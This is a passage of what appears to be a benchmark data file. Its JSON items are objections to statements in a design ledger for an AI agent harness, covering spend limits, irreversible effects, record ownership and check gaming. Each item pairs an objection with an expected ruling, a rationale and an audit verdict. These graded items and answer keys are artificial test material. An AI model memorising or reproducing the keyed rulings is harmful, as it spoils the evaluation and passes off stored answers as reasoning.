+   "objection": "ax05 stakes the whole project on the claim that Eukhe's guarantees are worth more as capability rises. The ledger's own scaling labels refute this. de19 (same behaviour on every machine) is labelled CONSTANT with the argument 'Structural', and de24 (published overhead) is labelled CONSTANT with 'Matters at every capability level'. A guarantee whose value is constant is not worth more as capability rises. Either the axiom is false as stated or these labels are wrong, and a 2028 reader will find the bet contradicted inside the document that makes it.",
+   "counterexample": "Take de19: pinned toolchain and locked packages give the same harness behaviour with a 2026 model and a 2029 model. Its value to the principal is identical in both years, as the ledger's CONSTANT label admits. This is a guarantee that is not worth more as capability rises, which is a direct counterexample to ax05.",
+   "repair": "Weaken ax05 to 'most guarantees are worth more as capability rises' and list the exceptions, or relabel de19 and de24 as LINEAR with an argument tying them to capability."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "objection to rhetoric, a promise or a claim that the ledger does not make",
+  "rationale": "ax05 does not claim that each guarantee rises in value. Its text is: 'Eukhe's bet is that its guarantees, taken together, are worth more as capability rises (th12)' and it adds 'Not every guarantee rises on its own; some keep a constant value.' CONSTANT labels on de19 and de24 are exactly what the axiom anticipates, so they are not a counterexample. th12(d) likewise allows constant value. The objection attacks a per-guarantee claim the ledger explicitly disclaims.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "ax05's text says the guarantees 'taken together' are worth more as capability rises and explicitly adds 'Not every guarantee rises on its own; some keep a constant value.' The objection reads ax05 as a per-guarantee claim, which the axiom disclaims in its own words. CONSTANT labels on de19 and de24 (and th02, th16, de16) are therefore anticipated, not a contradiction. The proposed repair ('weaken to most guarantees... list exceptions') is in substance already what ax05 says, and the scaling labels themselves serve as the list of exceptions. de24 is in any case a measured property, not a guarantee, so it is not even a candidate counterexample. No sharper term or missing premise is needed, so PARTLY is not defensible.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-I022d8f",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th13"
+   ],
+   "kind": "invalid-inference",
+   "severity": "high",
+   "objection": "th13 does not follow from its deps and contradicts itself. The derivation says of guidance as a whole that 'its effect falls with capability and does not bind an uncooperative model (pr12)'. But pr12 speaks only of elicitation, and says nothing about uncooperative models. Context is guidance by def12, so the derivation implies context's effect falls too, while the statement asserts 'Context keeps its value at every capability level'. The theorem therefore proves the opposite of its last sentence. With pr12 misapplied, the conclusion that no guarantee depends on guidance is also unsupported. The theorem should be struck.",
+   "counterexample": "Remaining budget is context under def12. By the derivation's own sentence ('guidance ... its effect falls with capability') its value falls; by the statement it 'keeps its value at every capability level'. Both cannot hold. No dep (pr12, ax06, ax05, def12) says anything about the value of context.",
+   "repair": "Withdraw th13 as a theorem. Restate the elicitation part as a PRACTICE resting on pr12, and add a separate PREMISE with a falsifier for 'context keeps its value'."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "derivation-overgeneralises-dep",
+  "rationale": "What is real: the derivation attributes to pr12 two things pr12 does not say. pr12 reads 'The marginal effect of elicitation on a capable model's success falls', yet the derivation writes 'Guidance ... its effect falls with capability and does not bind an uncooperative model (pr12)', widening elicitation to all guidance and adding non-cooperation. The sentence 'Context keeps its value at every capability level' has no dep or derivation step behind it, and the single FALLS label does not fit that part. What is overstated: the statement text itself is not contradictory. It scopes the decline to elicitation ('Elicitation is a practice') and separates context, exactly as def12 does. The no-guarantee conclusion does not need pr12: def12 says guidance 'acts only through the model's input', and ax06 excludes anything that depends on a model's cooperation. So the theorem is not false and should not be struck. The fix is to narrow the derivation to elicitation, cite def12 and ax06 for the non-binding step, and either support or separately label the context sentence.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection finds real defects in th13's derivation. pr12 covers only elicitation and says nothing about non-cooperation, yet the derivation cites it for 'guidance ... its effect falls with capability and does not bind an uncooperative model'. Read literally, that covers context too (context is guidance under def12), which clashes with the final sentence 'Context keeps its value at every capability level'. That sentence has no dep or derivation step behind it, and the single FALLS label does not fit it. But the objection overreaches. The statement text itself scopes the decline to elicitation and separates context, so the statement is not self-contradictory; only the derivation is loosely worded. The no-guarantee conclusion follows without pr12: def12 says guidance acts only through the model's input, and ax06 excludes anything that depends on a model's cooperation. The practice classification follows from pr12, ax05 and def18. So the theorem survives once the derivation is narrowed to elicitation, the non-binding step cites def12 and ax06, and the context claim gets an explicit premise or its own label. Striking it is not warranted, so LANDS is too strong; FAILS is not defensible because the mis-citation and the unsupported context sentence are genuine.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B175cd2",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pr02b"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "high",
+   "objection": "pr02b's falsifier does not test pr02b. The statement is about 'Total spend on delegated work'. The falsifier measures 'Spend per delegated project'. These move independently, so the premise can be true while its falsifier fires, and false while it stays silent. A premise whose falsifier measures a different quantity is in effect unfalsifiable, and th03 step (d), which rests on it, has no empirical support.",
+   "counterexample": "From 2026 to 2028 unit prices fall 10x, spend per project falls 10x in step, and the number of delegated projects rises 30x. Total spend triples, so the statement is true, yet the falsifier fires. Conversely, if the delegation market shrinks while each project costs the same, the statement is false and the falsifier is silent.",
+   "repair": "Delete pr02b and th03(d), or replace the falsifier with 'aggregate spend on agent inference and effects falls from 2026 to 2028'."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "statement-falsifier-quantity-mismatch",
+  "rationale": "What is real: the statement and the falsifier name different quantities. The statement says 'Total spend on delegated work'; the falsifier says 'Spend per delegated project falls in step with unit prices'. 'Total' has two defensible readings, aggregate across all delegation or total per run or project, and the falsifier matches only the second. th03(d) repeats 'Total spend does not fall with unit price' without settling which is meant, although a per-run limit needs the per-run reading. What is overstated: the premise is not unfalsifiable, since the falsifier is concrete, dated and observable. Under the per-project reading, which is the one th03 needs, the statement and falsifier line up. th03 does not lose its support either: its derivation lists (a)-(f), and (a), (c), (e), (f) do not use pr02b. The fix is one phrase, 'spend per delegated run or project', not deletion.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The mismatch is real: pr02b says \"Total spend on delegated work\" while its falsifier measures \"Spend per delegated project ... in step with unit prices\". Under an aggregate reading the two diverge, and the objection's counterexample (per-project spend down 10x, projects up 30x) is valid. th03(d) repeats the ambiguous wording. But the objection overreaches in three ways. The falsifier is concrete, dated and observable, so the premise is not unfalsifiable. Under the per-run or per-project reading, which is what a run-level limit in th03 needs, statement and falsifier line up. And th03 does not lose its support, since (a), (c), (e) and (f) do not rest on pr02b. The premise therefore survives with a sharper term (\"spend per delegated run or project\", or an aligned falsifier), not deletion. That is PARTLY. LANDS would endorse the overstated \"unfalsifiable / no empirical support / delete\" claim; FAILS would ignore a genuine statement-versus-falsifier mismatch that no other statement resolves.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B5bdea7",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "de18"
+   ],
+   "kind": "scaling-label",
+   "severity": "medium",
+   "objection": "de18's CONSTANT label rests on an empirical claim the ledger nowhere states: 'Price differences between models persist at every capability level'. That is a market forecast to 2029 with no PREMISE and no falsifier; de18's deps are only ax04 and ax02. It is also inconsistent with the tag. def18 defines a practice as 'a feature whose benefit depends on the model in use', yet the scaling argument says routing is 'economics, not a capability bet'. As capability rises the cheapest model becomes sufficient for nearly every task, so the try-cheaper-first ladder has nothing left to decide and its value falls like pc03's retries. The label is wrong; it should be FALLS.",
+   "counterexample": "By 2028 the cheapest tier completes 95% of delegated tasks at first attempt. Routing then picks the cheapest model every time and the escalation step almost never fires. The benefit over a fixed default is near zero, which is FALLS, not CONSTANT. Alternatively providers converge on a flat price and there is no 'cheaper model' to try.",
+   "repair": "Relabel de18 FALLS with argument 'the cheapest model suffices for more tasks as capability rises', and drop the claim about price differences."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "scaling-argument-hidden-premise",
+  "rationale": "What is real: the CONSTANT argument leans on an unstated empirical condition. 'Price differences between models persist at every capability level' appears only inside the scaling argument, with no PREMISE, no falsifier and no dep (deps are ax04, ax02). The line 'economics, not a capability bet' also sits awkwardly with def18's 'benefit depends on the model in use', and the ledger does not reconcile the two. What is overstated: FALLS is not shown. If price tiers persist and task difficulty rises with capability (pr01: longer tasks), choosing the cheapest sufficient model keeps saving spend, which ax04(4) values at every level. The objector's 2028 scenario is itself an unstated forecast. The statement is also already conditional ('where the expected total spend and time are lower'), so it claims no benefit where no cheaper sufficient model exists. The label is defensible given the missing premise. The fix is to state price dispersion as a premise with a falsifier, or make the label conditional on it, not to flip it to FALLS.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection finds a real defect: de18's CONSTANT label rests on 'price differences between models persist at every capability level', an empirical market claim that appears only in the scaling argument, with no PREMISE, no falsifier and no dep (deps are ax04 and ax02 only). The phrase 'economics, not a capability bet' also sits uneasily with def18's 'benefit depends on the model in use' and the ledger does not reconcile them. So FAILS is not defensible. But the objection's main demand, relabel to FALLS, is not established: its 2028 scenario (cheapest tier does 95% of tasks, or flat pricing) is itself an unstated forecast. pr01 says task length keeps growing, so the cheapest model need not stay sufficient, and ax04(4) values lower spend at every capability level. de18 is also already conditional ('where the expected total spend and time are lower'), so it claims no benefit where no cheaper sufficient model exists. The label therefore survives once price dispersion is stated as a premise with a falsifier, or the label is made conditional on it. That is exactly a 'missing premise made explicit', which is PARTLY rather than LANDS.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B15aa08",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th08"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "th08 claims irreversible effects get 'their own bound', but the bound is vacuous. The class comes from 'the effect's kind and target', and the kind of nearly every agent action is 'program run'. A program run's kind and target (a command line, a working directory) do not reveal whether it pays, sends or deletes. de20 is 'planned (today: no sandbox; programs run with the user's permissions)', so every irreversible act can be routed through a program run without touching the allowance. The summary's count of irreversible effects is then a false reassurance, in tension with ax03. The theorem is false as stated.",
+   "counterexample": "The principal sets the irreversible allowance to 0 and grants program runs. The agent runs `python deploy.py`, which posts customer data to an outside API and deletes a remote bucket. The harness saw one effect of kind 'program run'. Nothing drew on the allowance; the summary reports 0 irreversible effects.",
+   "repair": "Withdraw th08 until de20 is built, or classify every unconfined program run as irreversible so that it draws on the allowance."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "scope-left-open",
+  "rationale": "What is real: th08 leaves open how an unconfined program run itself is treated. It says 'A program run is undoable only within a snapshot the harness holds', but not whether a run that can act outside the snapshot draws on the allowance or is counted in 'the summary counts them'. Under one reading every unconfined run is irreversible and counted; under the other only payments, sends and deletions submitted as effects are. The headline 'Irreversible effects need their own bound' reads wider than what the allowance covers before de20. What is overstated: the theorem is not false or vacuous. It limits itself to 'effects the harness classifies as irreversible by kind and target', and def03 separates effects from consequences. It also concedes the objector's point in its own text: 'its consequences outside it are bounded only by confinement (de20)'. de20 adds that until confinement is built 'the report states that program runs were unconfined', so the summary is not a false claim under ax03. The allowance does bound payments, sends and deletions submitted as effects. The fix is to say whether an unconfined program run draws on the allowance and that the count covers classified effects only, not to withdraw the theorem.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection overstates. th08 limits itself to 'effects the harness classifies as irreversible by kind and target', def03 separates effects from consequences, and th08's last sentence concedes that a program run's consequences outside a snapshot 'are bounded only by confinement (de20)'. th07 and de20 also require the report to say runs were unconfined, so the count of classified effects is not a false claim under ax03. The allowance still binds payments, sends and deletions submitted as effects, so the theorem is neither vacuous nor false, and LANDS is not defensible. FAILS is not quite right either, because a real ambiguity remains. 'A program run is undoable only within a snapshot the harness holds' (th08, de08) does not say whether an unconfined run, which can always act outside the snapshot today, draws on the allowance and is counted. In the counterexample (allowance 0, program runs granted) the ledger does not settle whether the run is refused or allowed and reported as 0 irreversible effects. The headline 'Irreversible effects need their own bound' also reads wider than what is covered before de20. The fix is a sharper term: state how unconfined runs are treated and that the count covers classified effects only. Withdrawal is not needed.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B17c57f",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pr13"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "high",
+   "objection": "pr13 claims that the CONSEQUENCES one effect carries rise with capability. By def03, consequences are what follows outside the harness's decisions, including what a program does after it starts. The falsifier measures something else: 'effects per unit of completed work' on public benchmarks. That is a count of effects against work, not a measure of consequences per effect, and nothing in the ledger links the two. The premise is therefore unfalsifiable as written, and de20's SUPERLINEAR label, which rests on pr13, is unsupported.",
+   "counterexample": "From 2026 to 2028, effects per unit of completed work stay flat on benchmarks, but each program run now starts more subprocesses, network calls and file changes outside the harness's view. The falsifier fires although the premise as worded is true. Conversely, effects per unit of work could fall because tasks are batched into fewer requests while each program run does no more outside the harness than before; the falsifier stays silent although consequences per effect have not risen.",
+   "repair": "State the bridge in pr13: 'measured as completed work per effect; consequences per effect are taken to rise with it'. Alternatively, change the falsifier to a direct measure, such as observed system calls, network requests or files touched per program run, flat from 2026 to 2028."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "falsifier-proxy-mismatch",
+  "rationale": "Real: the text speaks of 'consequences one effect carries' (def03: outside the harness's decisions), while the falsifier counts 'Effects per unit of completed work'. The falsifier tests the inverse proxy (work per effect) and the link from work per effect to consequences per effect is an unstated condition; the two can come apart, as the counterexample shows. Overstated: the premise is not unfalsifiable. Its own gloss, 'a more capable agent does more inside one program run or one request', is exactly work per effect, and a flat effects-per-work figure does contradict that gloss, so the falsifier is a defensible, observable proxy. de20's scaling does not collapse; it only inherits the need for the bridge. The fix is one clause or a sharper measure, not withdrawal, so LANDS is too strong and FAILS ignores the real gap.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The gap is real. pr13 asserts that consequences per effect rise (def03: what follows outside the harness's decisions), but its falsifier counts effects per unit of completed work. That is an inverse proxy (work per effect), and no statement in the ledger links work per effect to consequences per effect. The counterexample shows the two can come apart in both directions. But \"unfalsifiable\" is overstated: pr13's own gloss (\"does more inside one program run or one request\") is roughly work per effect, so the falsifier is an observable, defensible proxy that does bear on the premise. de20's SUPERLINEAR label is not left unsupported; it only inherits the need for the bridge. The fix is one bridging clause or a direct measure (syscalls, network requests or files touched per program run), which is exactly a missing premise made explicit or a sharper term. LANDS is too strong because the premise survives with that repair; FAILS is wrong because no ledger statement supplies the bridge.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Bd7711e",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pc04"
+   ],
+   "kind": "scaling-label",
+   "severity": "medium",
+   "objection": "pc04's FALLS label is justified by 'pr12' and its only dependency is th13, but both are about elicitation. def12 defines elicitation as guidance whose effect comes from phrasing or adaptation to one model, and guidance as content acting only through the model's input. The size of a checked step is not prompt wording: it is how the harness structures work and where it invokes checks. So pr12 says nothing about step size, the scaling label has no support, and pc04 is filed under the wrong theorem; it is an orchestration design, not an elicitation practice.",
+   "counterexample": "A 2028 model gains nothing from model-specific prompt wording, so pr12 holds. Yet intermediate checked steps still catch gaming and wrong-goal drift early on multi-day runs (pr03b, pr06), so their value has not fallen. pr12 being true does not make pc04's value fall.",
+   "repair": "Replace the scaling argument with one that fits. For example: 'the step length a model completes correctly grows with capability (pr01), so splitting for competence matters less'. Add pr01 as a dependency and say that pc04 covers splitting done for competence, not checks placed for detecting gaming."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "scaling-argument-wrong-premise",
+  "rationale": "Real: pc04's scaling argument is the bare citation 'pr12', and pr12 is specifically 'The marginal effect of elicitation'. def12 limits elicitation to 'phrasing or adaptation to one model (prompt wording, argument repair, provider quirks)'. Step sizing fits that only under a generous reading of 'adaptation to one model', so the argument needs a premise it does not cite (pr01, growing task length) and the scope (competence splitting versus gaming detection) is left open. Overstated: the FALLS label itself is plausible and the text already supports it ('Smaller checked steps for weaker models, larger for stronger ones'). pc04 does meet def18 ('a feature whose benefit depends on the model in use'), and it says 'the guarantees stay the same', so it is not mis-tagged as a practice. The counterexample attacks a reading (steps as anti-gaming checks) that pc04 does not clearly assert. What is wrong is the cited support, not the label or the tag.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection is right about the support. pc04's scaling argument is the bare citation 'pr12' and its only dep is th13, both of which concern elicitation. def12 defines elicitation as guidance (content acting through the model's input) whose effect comes from phrasing or adaptation to one model. Step sizing is how the harness structures work and places checks, so it fits only under a strained reading of 'adaptation to one model'. The FALLS label therefore rests on a premise pc04 does not cite: pr01, growing unattended task length. The scope is also left open between splitting for competence and checks placed to detect gaming. The objection overreaches on the rest. FALLS itself is plausible and the objection's own repair keeps it. pc04 is correctly tagged PRACTICE under def18, since its benefit depends on the model in use and it says 'the guarantees stay the same'; it is not a mis-tagged design. The counterexample attacks an anti-gaming reading that pc04 does not assert, since its text ties step size to model strength. So pc04 survives once the missing premise and scope are made explicit, which is PARTLY. LANDS is too strong because neither the label nor the tag is wrong; FAILS is too weak because no ledger statement answers the citation gap.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B7e146c",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pr02b"
+   ],
+   "kind": "equivocation",
+   "severity": "high",
+   "objection": "pr02b asserts something about 'Total spend on delegated work', which is an aggregate. Its falsifier tests 'Spend per delegated project', which is a unit quantity. These are different variables. The falsifier can fire while the premise is true, and it can stay silent while the per-run reading that th03(d) actually needs is false. The premise is therefore not tested by its own falsifier, and th03's step (d) rests on an equivocation.",
+   "counterexample": "From 2026 to 2028, unit prices fall 10x and spend per project falls 10x in step, but principals delegate 30x more projects, so total spend triples. The falsifier fires and pr02b is declared false although 'total spend does not fall' is plainly true. Meanwhile per-run limits, which are th03's subject, really have become less important per project.",
+   "repair": "Pick one unit and use it in both places. Either 'Spend per delegated run does not fall as the unit price falls' with the existing falsifier, or keep 'total' and make the falsifier 'aggregate spend on delegated work per principal falls in step with unit prices'. Say which one th03(d) depends on."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "term-two-readings",
+  "rationale": "Real: the text says 'Total spend on delegated work' and the falsifier says 'Spend per delegated project'. 'Total' has two defensible readings (aggregate across projects, or the whole bill of one project as opposed to unit price), the statement does not say which, and under the aggregate reading the counterexample is valid. Overstated: under the other natural reading (total cost of a project versus unit price of inference) the claim and the falsifier line up exactly, and that is the reading th03(d) uses for run limits ('Total spend does not fall with unit price'). So the premise is not untested and th03 does not rest on a fallacy. Also, th03 has five other independent grounds (a)-(c), (e), (f), so 'high' severity and a broken theorem overclaim. The defect is an unstated unit that one word fixes.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The mismatch is real. pr02b says 'Total spend on delegated work', which most naturally reads as an aggregate, while its falsifier measures 'Spend per delegated project'. Under the aggregate reading the counterexample is valid: the falsifier fires while the premise holds. So FAILS is not defensible; no other statement fixes the unit.\n\nThe objection overreaches, though. 'Total' can also mean a project's whole bill as opposed to the unit price, and under that reading the premise and falsifier coincide. That is also the reading th03(d) needs for per-run limits. th03 further rests on independent grounds (a)-(c), (e) and (f), so the theorem does not rest on an equivocation, and the premise is not simply untested.\n\nThe premise survives once one unit is stated in both places (per run or project) and th03(d) is tied to it. That is the 'sharper term' case, so PARTLY rather than LANDS.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B753a3e",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th15",
+    "th08"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "th15 says that when the goal is wrong the harness owes 'a bound on the damage (the limits and authority)'. The ledger elsewhere denies that these bound damage. th08 says 'A spend limit bounds metered cost, not damage'. th03 says a limit 'bounds neither damage (th08) nor costs the harness does not meter'. th07 says a grant bounds 'the effects, not the consequences of programs already started'. So th15 promises the principal something its own dependencies (th03) say the harness cannot deliver. This is a direct contradiction, and an over-claim of the kind ax03 forbids.",
+   "counterexample": "A run with an underspecified goal ('clean up the repo') stays within a $5 limit and a grant to run programs in the project directory. One granted program run, unconfined (de20 is not built), deletes data outside any snapshot and pushes to a remote. Limits and authority were respected and the damage is unbounded. th15's 'bound on the damage' did not hold.",
+   "repair": "Reword th15 to say 'a bound on what the run can spend and on the effects it may make (limits, grants and the irreversible allowance of th08); consequences are bounded only where programs are confined (de20)'. Add th07 and th08 to th15's dependencies."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "loose-term-unstated-condition",
+  "rationale": "Real: th15 uses 'damage' for what 'the limits and authority' bound, while th08 and th03 reserve 'damage' for what a spend limit does NOT bound, and th07 limits grants to effects 'Until programs are confined (de20)'. th15 states neither the confinement condition nor the irreversible allowance, and it does not list th07 or th08 as dependencies although it invokes 'authority'. The word has two readings in this statement and a needed condition is missing. Overstated: it is not a flat contradiction. th15 names limits AND authority together, not spend limits alone; th08 itself supplies a separate bound for irreversible effects ('draw on an allowance the principal sets'), and th07 does bound effects. So a bound on the harness-mediated part of the damage does exist, and th15's derivation says only 'Limits bound what it costs (th03)'. The counterexample is the unconfined case the ledger already discloses (de20: 'the report states that program runs were unconfined'), so no ax03 breach follows. The statement needs tightening and extra dependencies, not rejection.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The textual clash is real. th15 owes 'a bound on the damage (the limits and authority)', while th03 says a limit 'bounds neither damage (th08)', th08 says a spend limit 'bounds metered cost, not damage', and th07 restricts grants to effects until de20 confinement. th15 also invokes authority without listing th07 or th08 as deps, and its derivation supports only 'Limits bound what it costs (th03)'. So FAILS is not defensible. LANDS overstates it. The parenthetical shows th15 means the existing mechanisms: limits, grants and (via th08) the irreversible allowance. Those do bound the harness-mediated part: spend, effects and classified irreversible effects. The counterexample is the unconfined case that th07 and de20 already disclose and report. ax03 governs reports, not this theorem's wording, so no ax03 breach follows. The obligation in th15 survives once 'damage' is replaced by a sharper term (spend and effects), the confinement condition is stated, and th07/th08 are added as deps. That is exactly PARTLY, and it matches the objection's own proposed repair, which is a rewording rather than a rejection.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B3dba87",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th10"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "th10 claims 'At most one core instance owns a run's record at a time; a superseded owner cannot write' and builds at-most-once launch on it. The only condition it states on storage is that it 'keeps acknowledged writes', and def14 lists storage only as 'storage that keeps an acknowledged write'. Durability does not give mutual exclusion. A store can keep every acknowledged write and still accept writes from two instances that each believe they own the run. The deps (pr08, th04) say why single ownership is wanted, not how it is obtained; the derivation even concedes 'Two owners of one record could each launch the same effect once'. So the single-owner clause is false as stated, and the at-most-once guarantee falls with it. The theorem should be withdrawn until it is proven.",
+   "counterexample": "Instance A owns run R and stalls (long pause, network partition). Instance B takes over and continues. A wakes, still believes it is owner, and appends 'intent: payment #7' to a durable append-only store that has no conditional write. The write is acknowledged and kept, so the storage condition of th10 is fully met, and A then launches the payment that B also launched. Two launches of one recorded effect, with every stated premise true.",
+   "repair": "Withdraw the single-owner and at-most-once sentences, or restate the whole theorem as a measured property."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "unstated-condition-on-trusted-base",
+  "rationale": "REAL: th10's only stated storage condition is 'storage keeps acknowledged writes', and def14 lists only 'storage that keeps an acknowledged write'. 'A superseded owner cannot write' also needs the storage to refuse a stale owner's write (an atomic conditional write or fencing token). That is a different property from durability, and neither th10 nor its deps (pr08, th04) state it. The counterexample is valid against the text as written. OVERSTATED: the clause is not false and the theorem need not be withdrawn or demoted. On storage that does reject stale-owner writes, single ownership holds, and since th09 requires an effect to be recorded 'before it happens', an owner that cannot write cannot launch. The rest of th10 (crash survival, 'reported interrupted, never repeated blindly', resend only under an honoured key) is untouched. The correct repair is narrow: add the fencing condition to th10 and to def14's storage entry. PARTLY: a missing condition, not a false theorem.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "PARTLY is right. th10 asserts \"at most one core instance owns a run's record; a superseded owner cannot write\", but the only storage property it or def14 states is durability of acknowledged writes. Mutual exclusion of a stale owner needs a further trusted-base property (atomic conditional write, fencing or a lease the store enforces). The deps pr08 and th04 motivate single ownership but do not supply it, and the derivation itself concedes that two owners would break at-most-once. The stalled-owner counterexample therefore holds against the text as written, so FAILS is not defensible; no named statement answers it. LANDS is not defensible either: the clause is true once the fencing condition is stated, and th09's record-before-effect rule then makes a fenced owner unable to launch. The rest of th10 (crash survival, interrupted-not-repeated, resend only under an honoured key) is untouched. Withdrawing the theorem or demoting it to a measured property overreaches, because the property is about the harness's own decisions and record relative to the trusted base, which is exactly def08's guarantee. The narrow repair is to add the fencing condition to th10 and to def14's storage entry.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Bd8a6a3",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pr03b",
+    "th12"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "high",
+   "objection": "pr03b is unfalsifiable in practice, and th12 leans on it for 's_j non-decreasing in c'. The claim is 'The rate of gaming per check does not fall as capability rises'. The falsifier is 'Gaming rates in held-out audits fall with each model generation from 2026 to 2028'. Three defects. (1) The falsifier is far stricter than the negation of the claim: it requires a fall at every generation, so a large net decline with one flat generation leaves pr03b standing. (2) The unit shifts. The claim is 'per check', while the audits (as in pr03a, 'under 0.1% of runs') count per run, and a run has a varying number of checks. (3) 'Rate of gaming' does not say whether it means the agent's propensity to game or the gaming an audit observes. Eukhe's own th05 and de03 take checks out of the worker's reach, so observed gaming can fall for harness reasons while propensity does not, or the reverse. No audit outcome can settle the premise under these conditions, so it is an axiom in premise's clothing and th12(a) and (c) are unsupported.",
+   "counterexample": "Audited gaming is 6% in 2026, 6% in early 2027, 1% in late 2027 and 0.5% in 2028. The rate clearly fell as capability rose, so the claim is false. It did not fall 'with each model generation' (the first step was flat), so the falsifier is not triggered. Separately, per-run gaming is flat while checks per run triple: the per-check rate fell by two thirds and the per-run audit shows nothing.",
+   "repair": "Re-tag pr03b as AXIOM and remove it from th12's deps, or delete it."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "falsifier-mismatch",
+  "rationale": "REAL: the falsifier does not match the claim. The text says the rate 'does not fall', and the falsifier requires that rates 'fall with each model generation'. A net fall that is not monotone per generation contradicts the claim without triggering the falsifier. The unit is also loose: the claim is 'per check', while the audits of pr03a are counted per 'runs'. And 'rate of gaming' does not say whether it is measured with or without out-of-reach checks in place. OVERSTATED: pr03b is not unfalsifiable. It names a concrete data source (held-out audits), a window (2026 to 2028) and a direction, and a steady decline would refute it. It is an empirical claim, so PREMISE is the right tag and re-tagging as AXIOM or deleting it is the wrong repair. th12 does not collapse either: it needs only that s_j is non-decreasing, and part (d) holds even with S constant. The right repair is to align the falsifier with the claim (for example, the per-check rate in 2028 audits is materially below the 2026 rate, with unit and audit condition fixed). PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "PARTLY is the right ruling. The defects are real: pr03b says the rate 'does not fall', but its falsifier needs a fall 'with each model generation', so a large non-monotone decline (the 6/6/1/0.5% example) contradicts the claim without triggering it. The unit also drifts: the claim is 'per check', while pr03a's audits count per run. And 'rate of gaming' does not say whether it is measured with or without out-of-reach checks (th05/de03) in place. But the headline charge and the repair overreach, so LANDS is not defensible: pr03b names a data source, a window and a direction, and a steady decline would refute it, so it is falsifiable and PREMISE is the correct tag, not AXIOM. th12 does not become unsupported either: it needs only s_j non-decreasing, which also rests on pr02a, pr07 and pr08 for the other classes, and part (d) holds with S constant. FAILS is not defensible because no other statement answers the falsifier mismatch or the unit ambiguity. pr03b survives once the falsifier matches the claim (e.g. per-check rate in 2028 audits materially below 2026, with unit and audit condition fixed).",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B7744ef",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pc02",
+    "th13"
+   ],
+   "kind": "contradiction",
+   "severity": "medium",
+   "objection": "pc02 contradicts the theorem it depends on. th13 says 'Context keeps its value at every capability level'. pc02 is 'Context management for long sessions; summaries the agent can reopen', has th13 as its only dep, and is labelled FALLS. By def12, Context is 'guidance that carries information the model cannot know otherwise'. A summary of earlier turns that have left the window is exactly that: the model cannot know those turns otherwise. So pc02 is Context in the ledger's own sense, th13 says its value is constant, and the FALLS label is wrong. The PRACTICE tag is wrong for the same reason: th13 makes only elicitation a practice. pc02 is mis-tagged and mis-labelled, and the pair pc02/th13 is inconsistent.",
+   "counterexample": "A 2029 model with a very large window runs a five-day session whose history still exceeds it. The reopenable summary is the only carrier of the principal's instruction from day one. Its value has not fallen at all, as th13 predicts for context, yet pc02 says FALLS.",
